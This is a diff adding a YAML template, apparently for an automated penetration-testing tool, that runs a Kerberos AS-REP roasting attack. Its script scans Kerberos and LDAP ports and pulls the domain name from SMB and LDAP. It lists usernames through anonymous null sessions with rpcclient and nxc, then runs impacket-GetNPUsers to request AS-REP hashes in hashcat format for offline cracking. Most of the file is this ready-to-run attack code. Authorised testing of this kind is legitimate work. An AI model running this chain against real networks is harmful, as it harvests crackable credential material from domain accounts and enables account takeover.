@@ -1,0 +1,66 @@
+# Kerberos AS-REP roast candidate collection.
+#
+# AS-REP roasting needs no password: find accounts with "Do not require Kerberos
+# pre-authentication", request an AS-REP, crack it offline. It needs a realm and
+# a username list, so this template derives both from SMB/LDAP and stops rather
+# than guessing. Kerberoasting (SPN TGS) needs a valid credential and is left to
+# the runbook and hash_crack.
+# Sources: harmj0y "Roasting AS-REPs"; MITRE T1558.004; RFC 4120.
+id: kerberos-asrep-scan
+name: Kerberos AS-REP roast check
+stage: identify
+applies_to: [windows, server]
+requires: [host:live]
+signature: [service:kerberos, port:88, port:464, service:ldap]
+noise: low
+blast: low
+timeout: 600
+success: [service:kerberos, service:ldap]
+produces: [service:kerberos, service:ldap]
+
+steps:
+  - name: kerberos ports
+    tool: net_scan
+    args: {target: "{target}", depth: services, ports: "53,88,389,445,464,636"}
+    keep_going: true
+
+  - name: asrep candidates
+    run: |
+      set -u
+      echo '[*] realm hints'
+      nxc smb {target} 2>/dev/null | head -3
+      domain=$(nxc smb {target} 2>/dev/null \
+        | sed -n 's/.*(domain:\([^)]*\)).*/\1/p' | head -1)
+      if [ -z "$domain" ]; then
+        domain=$(timeout 30 nmap -sT -Pn -p389 --script ldap-rootdse -T4 {target} 2>/dev/null \
+          | sed -n 's/.*defaultNamingContext: *DC=\([^,]*\),DC=\([^,]*\).*/\1.\2/p' | head -1)
+      fi
+      echo "[*] realm: ${domain:-unknown}"
+
+      users=/tmp/tera-asrep-users.$$.txt
+      out=/tmp/tera-asrep-hashes.$$.txt
+      : > "$users"
+      : > "$out"
+      rpcclient -U '' -N {target} -c 'enumdomusers' 2>/dev/null \
+        | sed -n 's/.*User:\[\([^]]*\)\].*/\1/p' | head -100 >> "$users"
+      nxc smb {target} -u '' -p '' --users 2>/dev/null \
+        | sed -n 's/.*\\\([A-Za-z0-9._-]*\).*/\1/p' | head -100 >> "$users"
+      sort -u "$users" -o "$users"
+      count=$(wc -l < "$users")
+      echo "[*] candidate usernames: $count"
+
+      if [ -n "$domain" ] && [ "$count" -gt 0 ]; then
+        impacket-GetNPUsers -dc-ip {target} -usersfile "$users" \
+          -no-pass -request -format hashcat -outputfile "$out" "$domain/" 2>&1 | tail -4
+        if [ -s "$out" ]; then
+          echo "[*] AS-REP material returned:"
+          sed -n '1,3p' "$out"
+          echo "[*] crack offline: hash_crack(hash, mode=18200). Never spray Kerberos."
+        else
+          echo "[*] no AS-REP hash: pre-auth enforced, no such account, or no users enumerated."
+        fi
+      else
+        echo "[*] no realm or no usernames; manual form:"
+        echo "    impacket-GetNPUsers <domain>/ -dc-ip {target} -usersfile users.txt -no-pass -request"
+      fi
+    keep_going: true
